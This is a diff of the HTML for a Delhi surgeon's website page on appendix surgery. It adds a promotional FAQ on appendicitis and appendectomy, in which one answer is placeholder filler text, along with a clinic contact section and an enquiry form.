+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-3dd6962 elementor-section-full_width elementor-section-height-default elementor-section-height-default" data-id="3dd6962" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-b3efe92" data-id="b3efe92" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-c4563e9 elementor-widget__width-inherit elementor-widget-mobile__width-inherit elementor-widget elementor-widget-elementskit-accordion" data-id="c4563e9" data-element_type="widget" data-e-type="widget" data-widget_type="elementskit-accordion.default">
+				<div class="elementor-widget-container">
+					<div class="ekit-wid-con" >
+        <div class="elementskit-accordion accordion-4" id="accordion-6a2eeb2904e47">
+
+            
+                <div class="elementskit-card active">
+                    <div class="elementskit-card-header" id="primaryHeading-0-c4563e9">
+                        <a href="#collapse-a7c2b486a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-a7c2b486a2eeb2904e47" aria-expanded="true" aria-controls="Collapse-a7c2b486a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title">1. Can the Appendix regrow after surgery?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-a7c2b486a2eeb2904e47" class=" show collapse" aria-labelledby="primaryHeading-0-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p>No, the appendix cannot regrow after surgery. Once the appendix is removed through appendix surgery, either via open appendectomy or laparoscopic appendectomy, it does not regenerate. The appendix is a vestigial organ, meaning it no longer plays a critical role in the body’s overall function. Removal of the appendix typically does not affect the body's health or immune function, and there are no known instances of the appendix regenerating after it has been surgically removed.</p>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                
+                <div class="elementskit-card ">
+                    <div class="elementskit-card-header" id="primaryHeading-1-c4563e9">
+                        <a href="#collapse-26c2f1c6a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-26c2f1c6a2eeb2904e47" aria-expanded="false" aria-controls="Collapse-26c2f1c6a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title">Who is the Leading Appendix Surgeon in Delhi?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-26c2f1c6a2eeb2904e47" class=" collapse" aria-labelledby="primaryHeading-1-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p>Far far away, behind the word mountains, far from the countries Vokalia and Consonantia, there live the blind texts. Separated they live in Bookmarksgrove right at the coast</p>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                
+                <div class="elementskit-card ">
+                    <div class="elementskit-card-header" id="primaryHeading-2-c4563e9">
+                        <a href="#collapse-4ad40196a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-4ad40196a2eeb2904e47" aria-expanded="false" aria-controls="Collapse-4ad40196a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title">What are the 5 stages of Appendicitis?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-4ad40196a2eeb2904e47" class=" collapse" aria-labelledby="primaryHeading-2-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p class="">Appendicitis generally progresses through several stages. Here are the common stages:</p><ol><li class=""><p class=""><strong>Initial Inflammation (Stage 1):</strong> This is the earliest stage where the appendix begins to swell due to a blockage. Mild abdominal pain may begin near the belly button.</p></li><li class=""><p class=""><strong>Localized Infection (Stage 2):</strong> The infection worsens, and the pain usually moves to the lower right abdomen. This is often where the condition is diagnosed and surgery is recommended.</p></li><li class=""><p class=""><strong>Advanced Infection (Stage 3):</strong> If left untreated, the appendix may rupture, releasing infectious contents into the abdomen, leading to peritonitis, a severe infection of the abdominal cavity.</p></li><li class=""><p class=""><strong>Peritonitis (Stage 4):</strong> The infection spreads throughout the abdomen, causing widespread inflammation and significant discomfort, requiring immediate medical attention.</p></li><li class=""><p class=""><strong>Abscess Formation (Stage 5):</strong> In some cases, an abscess forms around the appendix to contain the infection. While the abscess may be drained, surgery is still necessary for complete removal of the appendix.</p></li></ol><p class="">If you are experiencing symptoms of appendicitis, seeking Appendix Surgery in Delhi from an expert like Dr. Pawanindra Lal can ensure that you receive timely and effective treatment before complications arise.</p>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                
+                <div class="elementskit-card ">
+                    <div class="elementskit-card-header" id="primaryHeading-3-c4563e9">
+                        <a href="#collapse-f4cc4fa6a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-f4cc4fa6a2eeb2904e47" aria-expanded="false" aria-controls="Collapse-f4cc4fa6a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title">Is it OK to remove the Appendix?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-f4cc4fa6a2eeb2904e47" class=" collapse" aria-labelledby="primaryHeading-3-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p class="">Yes, it is perfectly safe to remove the appendix through <strong>appendix surgery</strong>, as it does not affect the body’s essential functions. The appendix is often considered a vestigial organ, and removal typically does not result in any long-term health issues. In fact, appendectomy is a life-saving procedure when treating appendicitis, as it prevents complications like rupture, infection, or peritonitis. The decision to remove the appendix is made based on the diagnosis of appendicitis, and Appendix Surgeon in Delhi, such as Dr. Pawanindra Lal, performs this surgery with great expertise to ensure a smooth recovery.</p><h4 class=""> </h4>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                
+                <div class="elementskit-card ">
+                    <div class="elementskit-card-header" id="primaryHeading-4-c4563e9">
+                        <a href="#collapse-44bccad6a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-44bccad6a2eeb2904e47" aria-expanded="false" aria-controls="Collapse-44bccad6a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title">What is the main reason for Appendix?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-44bccad6a2eeb2904e47" class=" collapse" aria-labelledby="primaryHeading-4-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p>The appendix is a small, finger-shaped organ attached to the large intestine, but its exact function remains a topic of debate among medical professionals. Historically, it was considered a vestigial organ with no significant role. Recent studies, however, suggest that the appendix may play a role in maintaining a healthy gut microbiome, particularly in storing beneficial bacteria that help repopulate the gut after illness. Despite this, the appendix is not essential for overall health, and its removal through appendix surgery does not cause any long-term harm to the body.</p>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                
+                <div class="elementskit-card ">
+                    <div class="elementskit-card-header" id="primaryHeading-5-c4563e9">
+                        <a href="#collapse-c51cd646a2eeb2904e47" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-c51cd646a2eeb2904e47" aria-expanded="false" aria-controls="Collapse-c51cd646a2eeb2904e47">
+                            
+                            <span class="ekit-accordion-title"> Is Appendix surgery painful?</span>
+
+                            
+                                <div class="ekit_accordion_icon_group">
+                                    <div class="ekit_accordion_normal_icon">
+                                        <!-- Normal Icon -->
+										<i class="icon icon-down-arrow1"></i>                                    </div>
+
+                                    <div class="ekit_accordion_active_icon">
+                                        <!-- Active Icon -->
+										<i class="icon icon-up-arrow"></i>                                    </div>
+                                </div>
+
+                            
+                                                    </a>
+                    </div>
+
+                    <div id="Collapse-c51cd646a2eeb2904e47" class=" collapse" aria-labelledby="primaryHeading-5-c4563e9" data-parent="#accordion-6a2eeb2904e47">
+
+                        <div class="elementskit-card-body ekit-accordion--content">
+                            <p class="">Appendix surgery is typically performed under general anesthesia, so patients do not feel any pain during the procedure. After surgery, however, some pain and discomfort are normal as the body begins to heal. The level of pain can vary depending on the type of surgery performed:</p><ul><li class=""><p class=""><strong>Laparoscopic Appendectomy</strong>: Since it is minimally invasive, it usually results in less post-operative pain, quicker recovery, and smaller scars.</p></li><li class=""><p class=""><strong>Open Appendectomy</strong>: This traditional approach may cause more discomfort post-surgery due to the larger incision made during the procedure.</p></li></ul><p class=""> </p>                        </div>
+
+                    </div>
+
+                </div><!-- .elementskit-card END -->
+
+                                        </div>
+    </div>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-c3062ec elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="c3062ec" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-062aea1" data-id="062aea1" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-84d3948 elementor-widget elementor-widget-spacer" data-id="84d3948" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-5192f3a elementor-widget elementor-widget-heading" data-id="5192f3a" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h3 class="elementor-heading-title elementor-size-default">Contact Us</h3>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-b9992b1 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="b9992b1" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-585c2a0" data-id="585c2a0" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-039fe3c elementor-mobile-align-start elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="039fe3c" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="icon icon-location"></i>						</span>
+										<span class="elementor-icon-list-text">2nd Floor, Indraprastha Apollo Hospital, Room No. 1257, Gate No. 10, New Delhi, Delhi 110076</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-72f14a5 elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="72f14a5" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="icon icon-phone-call1"></i>						</span>
+										<span class="elementor-icon-list-text">+91 9891209609,  011-23239279</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-c035cb6 elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="c035cb6" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="icon icon-email"></i>						</span>
+										<span class="elementor-icon-list-text">profplal@gmail.com</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-73c84d8 elementor-widget elementor-widget-google_maps" data-id="73c84d8" data-element_type="widget" data-e-type="widget" data-widget_type="google_maps.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-custom-embed">
+			<iframe loading="lazy"
+					src="https://maps.google.com/maps?q=Dr.%20Prof%20Pawanindra%20Lal%3A%20Laparoscopic%20Surgeon%20in%20Delhi%20NCR%20%7C%20Robotic%2C%20Gallbladder%2C%20Hernia%2C%20Best%20Bariatric%20Surgeon%20in%20Delhi&#038;t=m&#038;z=18&#038;output=embed&#038;iwloc=near"
+					title="Dr. Prof Pawanindra Lal: Laparoscopic Surgeon in Delhi NCR | Robotic, Gallbladder, Hernia, Best Bariatric Surgeon in Delhi"
+					aria-label="Dr. Prof Pawanindra Lal: Laparoscopic Surgeon in Delhi NCR | Robotic, Gallbladder, Hernia, Best Bariatric Surgeon in Delhi"
+			></iframe>
+		</div>
+						</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-635819a" data-id="635819a" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-67ab90e elementor-widget elementor-widget-wpforms" data-id="67ab90e" data-element_type="widget" data-e-type="widget" data-widget_type="wpforms.default">
+				<div class="elementor-widget-container">
+					<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/services/appendix-surgeon-in-delhi/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781542156"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-1"><input type="checkbox" id="dpdp-consent-1" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Appendix Surgeon in Delhi"><input type="hidden" name="page_url" value="https://pawanindralal.com/services/appendix-surgeon-in-delhi/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="1665"><input type="hidden" name="wpforms[post_id]" value="1665"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img loading="lazy" decoding="async" src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				</div>
 		
 	
 	
@@ -713,7 +1436,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 							<aside
 		class="footer-widget-area widget-area site-footer-focus-item footer-widget-area-inner" data-section="sidebar-widgets-footer-widget-3" aria-label="Footer Widget 3" role="region"		>
 			<section id="block-19" class="widget widget_block widget_media_image">
-<figure class="wp-block-image size-full is-resized"><img fetchpriority="high" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
+<figure class="wp-block-image size-full is-resized"><img loading="lazy" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
 </section><section id="block-24" class="widget widget_block widget_text">
 <p></p>
 </section>		</aside>
@@ -752,7 +1475,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 		class="footer-widget-area widget-area site-footer-focus-item footer-widget-area-inner" data-section="sidebar-widgets-footer-widget-1" aria-label="Footer Widget 1" role="region"				>
 			<section id="block-10" class="widget widget_block">
 <h5 class="has-text-color wp-block-heading" style="color:#ffffff">Our Services</h5>
-</section><section id="nav_menu-1" class="widget widget_nav_menu"><nav class="menu-our-services-container" aria-label="Menu"><ul id="menu-our-services" class="menu"><li id="menu-item-2309" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2309"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link">Appendix Surgeon in Delhi</a></li>
+</section><section id="nav_menu-1" class="widget widget_nav_menu"><nav class="menu-our-services-container" aria-label="Menu"><ul id="menu-our-services" class="menu"><li id="menu-item-2309" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1665 current_page_item menu-item-2309"><a href="/services/appendix-surgeon-in-delhi/" aria-current="page" class="menu-link">Appendix Surgeon in Delhi</a></li>
 <li id="menu-item-2304" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2304"><a href="/services/thyroid-surgeon-in-delhi/" class="menu-link">Thyroid Surgeon in Delhi</a></li>
 <li id="menu-item-2305" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2305"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link">Colorectal Surgeon in Delhi</a></li>
 <li id="menu-item-2306" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2306"><a href="/services/hernia-surgeon-in-delhi/" class="menu-link">Hernia Surgeon in Delhi</a></li>
@@ -768,7 +1491,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				<div class="footer-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility footer-navigation" id="footer-site-navigation" aria-label="Site Navigation: Footer Menu" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="footer-nav-wrap"><ul id="astra-footer-menu" class="ast-nav-menu ast-flex astra-footer-vertical-menu astra-footer-tablet-vertical-menu astra-footer-mobile-vertical-menu"><li id="menu-item-2043" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-2043"><a href="/" class="menu-link">Home</a></li>
 <li id="menu-item-2046" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2046"><a href="/about/" class="menu-link">About</a></li>
 <li id="menu-item-2044" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2044"><a href="/blog/" class="menu-link">Blog</a></li>
-<li id="menu-item-2172" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2172"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"></span></a></li>
+<li id="menu-item-2172" class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-2172"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"></span></a></li>
 <li id="menu-item-2045" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2045"><a href="/contact-us/" class="menu-link">Contact Us</a></li>
 </ul></div></nav></div>			</div>
 							</div>
@@ -817,7 +1540,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				
 		
 				<div class="pum-content popmake-content" tabindex="0">
-			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/projects/" data-token="4d825f12ebbdbaac3344f2bb1022fce2" data-token-time="1778555509"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Projects"><input type="hidden" name="page_url" value="https://pawanindralal.com/projects/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="309"><input type="hidden" name="wpforms[post_id]" value="309"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
+			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/services/appendix-surgeon-in-delhi/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781542156"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-2"><input type="checkbox" id="dpdp-consent-2" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Appendix Surgeon in Delhi"><input type="hidden" name="page_url" value="https://pawanindralal.com/services/appendix-surgeon-in-delhi/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="1665"><input type="hidden" name="wpforms[post_id]" value="1665"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
 		</div>
 
 				
@@ -853,13 +1576,12 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 					document.addEventListener( event, lazyloadRunObserver );
 				} );
 			</script>
-			<link rel='stylesheet' id='elementor-icons-ekiticons-css' href='/wp-content/plugins/elementskit-lite/modules/elementskit-icon-pack/assets/css/ekiticons.css?ver=3.9.2' media='all' />
-<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.0.4' media='all' />
+			<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.1' media='all' />
 <script id="astra-theme-js-js-extra">
 var astra = {"break_point":"921","isRtl":"","is_scroll_to_id":"","is_scroll_to_top":"","is_header_footer_builder_active":"1","responsive_cart_click":"flyout","is_dark_palette":""};
 </script>
 <script src="/wp-content/themes/astra/assets/js/minified/frontend.min.js?ver=4.13.1" id="astra-theme-js-js"></script>
-<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/widget-scripts.js?ver=3.9.2" id="ekit-widget-scripts-js"></script>
